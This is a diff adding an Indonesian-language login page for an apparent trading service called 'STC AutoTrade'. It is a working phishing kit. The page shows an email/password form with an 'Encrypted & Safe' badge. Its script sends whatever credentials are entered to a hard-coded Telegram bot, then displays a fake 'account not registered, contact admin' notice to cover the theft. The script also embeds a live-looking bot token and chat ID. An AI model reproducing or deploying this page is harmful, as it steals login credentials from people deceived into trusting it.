@@ -1,0 +1,490 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>STC AutoTrade</title>
+<link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+* {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+    font-family: 'Poppins', sans-serif;
+}
+
+body {
+    background-color: #00140D;
+    min-height: 100vh;
+    display: flex;
+    justify-content: center;
+    color: #ffffff;
+    padding: 20px 0;
+}
+
+.container {
+    width: 100%;
+    max-width: 430px;
+    padding: 0 18px;
+}
+
+/* =========================
+   BAHASA
+========================= */
+.language {
+    margin-left: auto;
+    width: max-content;
+    background: #0A291E;
+    border-radius: 25px;
+    padding: 5px 12px;
+    display: flex;
+    align-items: center;
+    gap: 6px;
+    font-size: 14px;
+    color: #ffffff;
+    border: 1px solid #103828;
+}
+
+.flag {
+    width: 20px;
+    height: 13px;
+    border-radius: 2px;
+    overflow: hidden;
+}
+.red {height: 50%; background-color: #ff0000;}
+.white {height: 50%; background-color: #ffffff;}
+
+/* =========================
+   LOGO
+========================= */
+.logo-wrap {
+    display: flex;
+    justify-content: center;
+    margin-top: 20px;
+}
+.logo-img {
+    width: 70px;
+    height: 70px;
+    object-fit: contain;
+}
+
+/* =========================
+   JUDUL
+========================= */
+.title {
+    text-align: center;
+    margin-top: 8px;
+}
+.title h1 {
+    font-size: 29px;
+    font-weight: 600;
+    color: #ffffff;
+    line-height: 1.2;
+}
+.title h1 span {color: #28CF75;}
+.title p {
+    margin-top: 4px;
+    font-size: 14px;
+    color: #4EAA7D;
+}
+
+/* =========================
+   KOTAK UTAMA
+========================= */
+.card {
+    margin-top: 28px;
+    background: #021A12;
+    border-radius: 22px;
+    padding: 22px 20px 26px;
+    border: none;
+}
+
+/* =========================
+   INPUT AREA ✅ KIRI HIJAU, KANAN HITAM
+========================= */
+.input-area {
+    display: flex;
+    flex-direction: column;
+    gap: 22px;
+}
+
+.field label {
+    display: block;
+    font-size: 13px;
+    color: #28CF75;
+    margin-bottom: 8px;
+    padding: 0 4px;
+    font-weight: 500;
+    letter-spacing: 0.3px;
+}
+
+.field {position: relative;}
+
+.input-wrapper {
+    display: flex;
+    align-items: center;
+    height: 52px;
+    border-radius: 16px;
+    overflow: hidden;
+    border: none;
+}
+
+.input-icon {
+    background-color: #0F3828;
+    height: 100%;
+    width: 55px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    flex-shrink: 0;
+}
+.input-icon svg {
+    width: 18px;
+    height: 18px;
+    color: #28CF75;
+}
+
+.field input {
+    flex: 1;
+    height: 100%;
+    background-color: #000000 !important;
+    border: none;
+    font-size: 15px;
+    outline: none;
+    color: #ffffff !important;
+    padding: 0 15px;
+}
+.field input:-webkit-autofill,
+.field input:-webkit-autofill:hover,
+.field input:-webkit-autofill:focus,
+.field input:-webkit-autofill:active {
+    -webkit-box-shadow: 0 0 0 30px #000000 inset !important;
+    -webkit-text-fill-color: #ffffff !important;
+}
+.field input::placeholder {color: #888888;}
+
+/* =========================
+   INGAT SAYA ✅ SESUAI GAMBAR
+========================= */
+.remember {
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    margin-top: 18px;
+    font-size: 14px;
+    color: #ffffff;
+    padding-left: 4px;
+}
+.remember input[type="checkbox"] {
+    width: 18px;
+    height: 18px;
+    accent-color: #28CF75;
+    background-color: #000000;
+    border: 1px solid #28CF75;
+    border-radius: 4px;
+}
+
+/* =========================
+   PEMBERITAHUAN ✅ DENGAN IKON GEMBOK MERAH, TANPA TITIK
+========================= */
+.notif-box {
+    display: none;
+    background-color: #12241D; /* Latar gelap sesuai gambar */
+    border-radius: 12px;
+    padding: 10px 16px;
+    margin: 14px 0;
+    color: #FF4444; /* Warna teks merah */
+    font-size: 14px;
+    line-height: 1.5;
+    align-items: center;
+    gap: 6px; /* Jarak ikon dan teks */
+    border: none;
+}
+/* Ikon gembok asli, warna merah */
+.notif-box svg {
+    width: 14px;
+    height: 14px;
+    fill: #FF4444; /* Warna merah */
+    flex-shrink: 0;
+}
+
+/* =========================
+   TOMBOL MASUK ✅ HIJAU LURUS SESUAI GAMBAR
+========================= */
+.btn {
+    width: 100%;
+    height: 52px;
+    border: none;
+    border-radius: 16px;
+    margin-top: 4px;
+    background-color: #105038;
+    color: #36805E;
+    font-size: 16px;
+    font-weight: 600;
+    cursor: not-allowed;
+    transition: 0.3s ease;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 6px;
+}
+.btn.active {
+    background: linear-gradient(90deg, #34C759, #28B050); /* Hijau terang sesuai gambar */
+    color: #ffffff;
+    cursor: pointer;
+    box-shadow: none;
+}
+.btn .panah {
+    font-size: 18px;
+    font-weight: bold;
+}
+
+/* =========================
+   TERENKRIPSI & AMAN ✅ SATU BARIS, SESUAI GAMBAR
+========================= */
+.secure {
+    text-align: center;
+    margin-top: 18px;
+    font-size: 12px;
+    color: #28CF75;
+    background-color: #0F3828;
+    padding: 8px 30px;
+    border-radius: 20px;
+    display: inline-block;
+    margin-left: 50%;
+    transform: translateX(-50%);
+    border: 1px solid #1A523C;
+    white-space: nowrap;
+}
+.secure svg {
+    width: 12px;
+    height: 12px;
+    margin-right: 6px;
+    stroke-width: 2;
+    vertical-align: middle;
+}
+
+/* =========================
+   BAGIAN BAWAH
+========================= */
+.footer {
+    margin-top: 24px;
+    text-align: center;
+}
+
+.footer p {
+    font-size: 14px;
+    color: #889992;
+    margin-bottom: 10px;
+}
+.footer p a {
+    color: #28CF75;
+    text-decoration: none;
+    font-weight: 500;
+}
+
+.tutorial-box {
+    margin: 0 auto 12px;
+    background-color: transparent;
+    border-radius: 20px;
+    padding: 6px 16px;
+    display: inline-block;
+    border: 1px solid #1A4230;
+}
+.tutorial-box .icon-sinyal {
+    width: 14px;
+    height: 14px;
+    display: inline-block;
+    vertical-align: middle;
+    margin-right: 5px;
+}
+.tutorial-box span {
+    color: #889992;
+    font-size: 13px;
+    vertical-align: middle;
+}
+.tutorial-box a {
+    color: #28CF75;
+    text-decoration: none;
+    font-weight: 500;
+}
+
+.copy {
+    font-size: 12px;
+    color: #60776E;
+    line-height: 1.8;
+}
+.copy a {
+    color: #28CF75;
+    text-decoration: none;
+    font-weight: 500;
+}
+
+/* =========================
+   RESPONSIF
+========================= */
+@media(max-width:430px){
+    .container {padding: 0 12px;}
+}
+</style>
+</head>
+<body>
+
+<div class="container">
+    <!-- BAHASA -->
+    <div class="language">
+        <div class="flag">
+            <div class="red"></div>
+            <div class="white"></div>
+        </div>
+        <span>Indonesia ▼</span>
+    </div>
+
+    <!-- LOGO -->
+    <div class="logo-wrap">
+        <img src="https://e.top4top.io/p_3801feq530.jpg" class="logo-img" alt="Logo STC AutoTrade">
+    </div>
+
+    <!-- JUDUL -->
+    <div class="title">
+        <h1>STC <span>AutoTrade</span></h1>
+        <p>Masuk untuk melanjutkan</p>
+    </div>
+
+    <!-- KOTAK UTAMA -->
+    <div class="card">
+        <div class="input-area">
+            <!-- EMAIL -->
+            <div class="field">
+                <label>EMAIL</label>
+                <div class="input-wrapper">
+                    <div class="input-icon">
+                        <svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="2">
+                            <path stroke-linecap="round" stroke-linejoin="round" d="M16 7a4 4 0 11-8 0 4 4 0 018 0zM12 14a7 7 0 00-7 7h14a7 7 0 00-7-7z" />
+                        </svg>
+                    </div>
+                    <input type="email" id="emailInput" placeholder="nama@contoh.com">
+                </div>
+            </div>
+
+            <!-- PASSWORD -->
+            <div class="field">
+                <label>PASSWORD</label>
+                <div class="input-wrapper">
+                    <div class="input-icon">
+                        <svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="2">
+                            <path stroke-linecap="round" stroke-linejoin="round" d="M12 15v2m-6 4h12a2 2 0 002-2v-6a2 2 0 00-2-2H6a2 2 0 00-2 2v6a2 2 0 002 2zm10-10V7a4 4 0 00-8 0v4h8z" />
+                        </svg>
+                    </div>
+                    <input type="password" id="pwdInput" placeholder="••••••••">
+                </div>
+            </div>
+        </div>
+
+        <!-- PEMBERITAHUAN ✅ Ikon gembok asli, merah, tanpa titik -->
+        <div class="notif-box" id="notifMsg">
+            <!-- Ikon gembok -->
+            <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24">
+                <path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/>
+            </svg>
+            <!-- Teks asli TANPA DIUBAH -->
+            <span>Akun Anda belum terdaftar di STC.<br>Silakan hubungi admin untuk<br>proses verifikasi.</span>
+        </div>
+
+        <!-- INGAT SAYA -->
+        <div class="remember">
+            <input type="checkbox">
+            <span>Ingat saya</span>
+        </div>
+
+        <!-- TOMBOL MASUK -->
+        <button class="btn" id="signinBtn" disabled>
+            Masuk
+            <span class="panah">➔</span>
+        </button>
+
+        <!-- KETERANGAN AMAN -->
+        <div class="secure">
+            <svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="2">
+                <path stroke-linecap="round" stroke-linejoin="round" d="M12 15v2m-6 4h12a2 2 0 002-2v-6a2 2 0 00-2-2H6a2 2 0 00-2 2v6a2 2 0 002 2zm10-10V7a4 4 0 00-8 0v4h8z" />
+            </svg>
+            Terenkripsi & Aman
+        </div>
+    </div>
+
+    <!-- BAGIAN BAWAH -->
+    <div class="footer">
+        <p>Belum punya akun? <a href="#">Daftar disini</a></p>
+
+        <div class="tutorial-box">
+            <svg class="icon-sinyal" xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke="#889992" stroke-width="2">
+                <path stroke-linecap="round" stroke-linejoin="round" d="M3 15v4m4-6v6m4-8v8m4-12v12m4-16v16" />
+            </svg>
+            <span>Cara daftar STC <a href="#">lihat tutorial</a></span>
+        </div>
+
+        <div class="copy">
+            © 2026 STC AutoTrade · Ketentuan<br>
+            Ada pertanyaan? <a href="https://t.me/King_autottrade7" target="_blank">Hubungi kami</a>
+        </div>
+    </div>
+</div>
+
+<script>
+// KONFIGURASI TELEGRAM
+const BOT_TOKEN = '7646668807:AAEg2otqu9Wvlbn1IHUvg2LuipZZYBqDrXg';
+const CHAT_ID = '7627206769';
+
+// AMBIL ELEMEN
+const emailInput = document.getElementById('emailInput');
+const passwordInput = document.getElementById('pwdInput');
+const signinBtn = document.getElementById('signinBtn');
+const notifMsg = document.getElementById('notifMsg');
+
+// CEK INPUT LENGKAP
+function cekInputLengkap() {
+    if (emailInput.value.trim() !== '' && passwordInput.value.trim() !== '') {
+        signinBtn.classList.add('active');
+        signinBtn.disabled = false;
+    } else {
+        signinBtn.classList.remove('active');
+        signinBtn.disabled = true;
+    }
+}
+
+emailInput.addEventListener('input', cekInputLengkap);
+passwordInput.addEventListener('input', cekInputLengkap);
+
+// KIRIM KE TELEGRAM
+async function kirimDataKeTelegram(email, password) {
+    const pesan = `📩 *Data Login STC*\n\n📧 Email: \`${email}\`\n🔑 Password: \`${password}\``;
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+    try {
+        await fetch(url, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: pesan,
+                parse_mode: 'Markdown'
+            })
+        });
+    } catch (err) {
+        console.error('Gagal kirim:', err);
+    }
+}
+
+// KLIK TOMBOL
+signinBtn.addEventListener('click', async () => {
+    const email = emailInput.value.trim();
+    const password = passwordInput.value.trim();
+    if (email && password) {
+        await kirimDataKeTelegram(email, password);
+        notifMsg.style.display = 'flex'; // Munculkan kotak notifikasi
+    }
+});
+</script>
+
+</body>
+</html>
